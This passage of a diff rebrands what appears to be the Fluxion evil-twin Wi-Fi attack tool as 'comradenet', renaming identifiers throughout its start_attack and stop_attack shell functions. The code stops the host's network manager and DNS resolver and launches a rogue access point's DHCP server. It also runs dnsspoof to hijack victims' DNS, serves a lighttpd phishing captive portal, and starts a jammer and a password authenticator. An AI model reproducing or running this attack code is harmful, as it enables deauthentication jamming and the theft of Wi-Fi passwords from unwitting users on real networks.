     CaptivePortalWebServiceXtermPID="" # Clear service PID
   fi
 
   # Kill captive portal web server.
   if [ "$CaptivePortalWebServicePID" ]; then
-    fluxion_kill_lineage $CaptivePortalWebServicePID
+    comradenet_kill_lineage $CaptivePortalWebServicePID
     CaptivePortalWebServicePID="" # Clear service PID
   fi
-  # Fallback: kill any lighttpd using fluxion's workspace config (handles daemon-restart edge cases).
-  pkill -f "lighttpd.*$FLUXIONWorkspacePath" &>/dev/null || true
+  # Fallback: kill any lighttpd using comradenet's workspace config (handles daemon-restart edge cases).
+  pkill -f "lighttpd.*$COMRADENETWorkspacePath" &>/dev/null || true
 
   # Kill DNS service if one is found.
   if [ "$CaptivePortalDNSServiceXtermPID" ]; then
-    fluxion_kill_lineage $CaptivePortalDNSServiceXtermPID
+    comradenet_kill_lineage $CaptivePortalDNSServiceXtermPID
     CaptivePortalDNSServiceXtermPID="" # Clear parent PID
   fi
 
   # Kill DHCP service.
   if [ "$CaptivePortalDHCPServiceXtermPID" ]; then
-    fluxion_kill_lineage $CaptivePortalDHCPServiceXtermPID
+    comradenet_kill_lineage $CaptivePortalDHCPServiceXtermPID
     CaptivePortalDHCPServiceXtermPID="" # Clear parent PID
   fi
-  sandbox_remove_workfile "$FLUXIONWorkspacePath/clients.txt"
+  sandbox_remove_workfile "$COMRADENETWorkspacePath/clients.txt"
 
   captive_portal_stop_interface
 
@@ -1701,30 +1701,30 @@ stop_attack() {
   if [ "$CaptivePortalNetworkManagerShutoff" != "disabled" ]; then
     if [ -x "$(command -v systemctl)" ]; then
       if [ "$CaptivePortalDisabledNetworkManager" ]; then
-        systemctl restart network-manager.service &>> $FLUXIONOutputDevice
-        systemctl restart networkmanager.service &>> $FLUXIONOutputDevice
-        systemctl restart networking.service &>> $FLUXIONOutputDevice
+        systemctl restart network-manager.service &>> $COMRADENETOutputDevice
+        systemctl restart networkmanager.service &>> $COMRADENETOutputDevice
+        systemctl restart networking.service &>> $COMRADENETOutputDevice
 
         # Reset disabled network-manager flag.
         CaptivePortalDisabledNetworkManager=""
       fi
       if [ "$CaptivePortalDisabledResolveD" ]; then
-        systemctl restart systemd-resolved.service &>> $FLUXIONOutputDevice
+        systemctl restart systemd-resolved.service &>> $COMRADENETOutputDevice
 
         # Reset disabled network-manager flag.
         CaptivePortalDisabledResolveD=""
       fi
     elif [ -x "$(command -v service)" ]; then
       if [ "$CaptivePortalDisabledNetworkManager" ]; then
-        service network-manager restart &>> $FLUXIONOutputDevice
-        service networkmanager restart &>> $FLUXIONOutputDevice
-        service networking restart &>> $FLUXIONOutputDevice
+        service network-manager restart &>> $COMRADENETOutputDevice
+        service networkmanager restart &>> $COMRADENETOutputDevice
+        service networking restart &>> $COMRADENETOutputDevice
 
         # Reset disabled network-manager flag.
         CaptivePortalDisabledNetworkManager=""
       fi
       if [ "$CaptivePortalDisabledResolveD" ]; then
-        service systemd-resolved restart &>> $FLUXIONOutputDevice
+        service systemd-resolved restart &>> $COMRADENETOutputDevice
 
         # Reset disabled network-manager flag.
         CaptivePortalDisabledResolveD=""
@@ -1748,34 +1748,34 @@ start_attack() {
     CaptivePortalDisabledResolveD=""
     # Start the network-manager if it's disabled.
     if [ -x "$(command -v systemctl)" ]; then
-      if systemctl status network-manager.service &>> $FLUXIONOutputDevice ||
-         systemctl status networkmanager.service &>> $FLUXIONOutputDevice; then
-        systemctl stop network-manager.service &>> $FLUXIONOutputDevice
-        systemctl stop networkmanager.service &>> $FLUXIONOutputDevice
+      if systemctl status network-manager.service &>> $COMRADENETOutputDevice ||
+         systemctl status networkmanager.service &>> $COMRADENETOutputDevice; then
+        systemctl stop network-manager.service &>> $COMRADENETOutputDevice
+        systemctl stop networkmanager.service &>> $COMRADENETOutputDevice
         CaptivePortalDisabledNetworkManager=1
       else
-        echo "No network managers appear to be running." >> $FLUXIONOutputDevice
+        echo "No network managers appear to be running." >> $COMRADENETOutputDevice
       fi
-      if systemctl status systemd-resolved.service &>> $FLUXIONOutputDevice; then
-        systemctl stop systemd-resolved.service &>> $FLUXIONOutputDevice
+      if systemctl status systemd-resolved.service &>> $COMRADENETOutputDevice; then
+        systemctl stop systemd-resolved.service &>> $COMRADENETOutputDevice
         CaptivePortalDisabledResolveD=1
       else
-        echo "No DNS resolvers appear to be running." >> $FLUXIONOutputDevice
+        echo "No DNS resolvers appear to be running." >> $COMRADENETOutputDevice
       fi
     elif [ -x "$(command -v service)" ]; then
-      if service network-manager status &>> $FLUXIONOutputDevice ||
-         service networkmanager status &>> $FLUXIONOutputDevice; then
-        service network-manager stop &>> $FLUXIONOutputDevice
-        service networkmanager stop &>> $FLUXIONOutputDevice
+      if service network-manager status &>> $COMRADENETOutputDevice ||
+         service networkmanager status &>> $COMRADENETOutputDevice; then
+        service network-manager stop &>> $COMRADENETOutputDevice
+        service networkmanager stop &>> $COMRADENETOutputDevice
         CaptivePortalDisabledNetworkManager=1
       else
-        echo "No network managers appear to be running." >> $FLUXIONOutputDevice
+        echo "No network managers appear to be running." >> $COMRADENETOutputDevice
       fi
-      if service systemd-resolved status &>> $FLUXIONOutputDevice; then
-        service systemd-resolved stop &>> $FLUXIONOutputDevice
+      if service systemd-resolved status &>> $COMRADENETOutputDevice; then
+        service systemd-resolved stop &>> $COMRADENETOutputDevice
         CaptivePortalDisabledResolveD=1
       else
-        echo "No DNS resolvers appear to be running." >> $FLUXIONOutputDevice
+        echo "No DNS resolvers appear to be running." >> $COMRADENETOutputDevice
       fi
     fi
   fi
@@ -1783,7 +1783,7 @@ start_attack() {
   captive_portal_start_interface
 
 
-  echo -e "$FLUXIONVLine $CaptivePortalStartingDHCPServiceNotice"
+  echo -e "$COMRADENETVLine $CaptivePortalStartingDHCPServiceNotice"
   # kea-dhcp4's PID file, lock file and lease file all live under paths
   # (/run/kea, /run/lock/kea, /var/lib/kea) that are normally created by
   # systemd's RuntimeDirectory=/StateDirectory= when the packaged service
@@ -1792,44 +1792,44 @@ start_attack() {
   # it's also what the distro's kea-dhcp4 AppArmor profile expects.
   mkdir -p /run/kea /run/lock/kea /var/lib/kea
   # Clear any previous log entries
-  > "$FLUXIONWorkspacePath/clients.txt"
-  fluxion_window_open CaptivePortalDHCPServiceXtermPID \
-    "FLUXION AP DHCP Service" "$TOPLEFT" "black" "#CCCC00" \
-    "KEA_LOCKFILE_DIR=/run/lock/kea kea-dhcp4 ${FLUXIONDebug:+-d }-c \"$FLUXIONWorkspacePath/kea-dhcp4.conf\" 2>&1 | tee -a \"$FLUXIONWorkspacePath/clients.txt\""
+  > "$COMRADENETWorkspacePath/clients.txt"
+  comradenet_window_open CaptivePortalDHCPServiceXtermPID \
+    "COMRADENET AP DHCP Service" "$TOPLEFT" "black" "#CCCC00" \
+    "KEA_LOCKFILE_DIR=/run/lock/kea kea-dhcp4 ${COMRADENETDebug:+-d }-c \"$COMRADENETWorkspacePath/kea-dhcp4.conf\" 2>&1 | tee -a \"$COMRADENETWorkspacePath/clients.txt\""
   echo "DHCP Service: $CaptivePortalDHCPServiceXtermPID" \
-    >> $FLUXIONOutputDevice
+    >> $COMRADENETOutputDevice
 
-  echo -e "$FLUXIONVLine $CaptivePortalStartingDNSServiceNotice"
-  fluxion_window_open CaptivePortalDNSServiceXtermPID \
-    "FLUXION AP DNS Service" "$BOTTOMLEFT" "black" "#99CCFF" \
-    "dnsspoof -i ${CaptivePortalAccessInterface} -f \"$FLUXIONWorkspacePath/hosts\""
+  echo -e "$COMRADENETVLine $CaptivePortalStartingDNSServiceNotice"
+  comradenet_window_open CaptivePortalDNSServiceXtermPID \
+    "COMRADENET AP DNS Service" "$BOTTOMLEFT" "black" "#99CCFF" \
+    "dnsspoof -i ${CaptivePortalAccessInterface} -f \"$COMRADENETWorkspacePath/hosts\""
   echo "DNS Service: $CaptivePortalDNSServiceXtermPID" \
-    >> $FLUXIONOutputDevice
+    >> $COMRADENETOutputDevice
 
-  echo -e "$FLUXIONVLine $CaptivePortalStartingWebServiceNotice"
+  echo -e "$COMRADENETVLine $CaptivePortalStartingWebServiceNotice"
   # Clear any previous log entries
-  > "$FLUXIONWorkspacePath/lighttpd.log"
+  > "$COMRADENETWorkspacePath/lighttpd.log"
   # Run lighttpd with -D (foreground, no fork) so $! captures the real PID.
-  lighttpd -D -f "$FLUXIONWorkspacePath/lighttpd.conf" \
-    &>> $FLUXIONOutputDevice &
+  lighttpd -D -f "$COMRADENETWorkspacePath/lighttpd.conf" \
+    &>> $COMRADENETOutputDevice &
   CaptivePortalWebServicePID=$!
 
-  fluxion_window_open CaptivePortalWebServiceXtermPID \
-    "FLUXION Web Service" "$BOTTOM" "black" "#00CC00" \
-    "tail -f \"$FLUXIONWorkspacePath/lighttpd.log\""
+  comradenet_window_open CaptivePortalWebServiceXtermPID \
+    "COMRADENET Web Service" "$BOTTOM" "black" "#00CC00" \
+    "tail -f \"$COMRADENETWorkspacePath/lighttpd.log\""
   echo "Web Service: $CaptivePortalWebServiceXtermPID" \
-    >> $FLUXIONOutputDevice
+    >> $COMRADENETOutputDevice
 
   captive_portal_start_jammer_service
   echo "Jammer Service: $CaptivePortalJammerServiceXtermPID" \
-    >> $FLUXIONOutputDevice
+    >> $COMRADENETOutputDevice
 
-  echo -e "$FLUXIONVLine $CaptivePortalStartingAuthenticatorServiceNotice"
-  fluxion_window_open CaptivePortalAuthenticatorServiceXtermPID \
-    "FLUXION AP Authenticator" "$TOPRIGHT" "black" "#CCCCCC" \
-    "$FLUXIONWorkspacePath/captive_portal_authenticator.sh"
+  echo -e "$COMRADENETVLine $CaptivePortalStartingAuthenticatorServiceNotice"
+  comradenet_window_open CaptivePortalAuthenticatorServiceXtermPID \
+    "COMRADENET AP Authenticator" "$TOPRIGHT" "black" "#CCCCCC" \
+    "$COMRADENETWorkspacePath/captive_portal_authenticator.sh"
   echo "Auth Service: $CaptivePortalAuthenticatorServiceXtermPID" \
-    >> $FLUXIONOutputDevice
+    >> $COMRADENETOutputDevice
 }
 
-# FLUXSCRIPT END
+# COMRADENETSCRIPT END
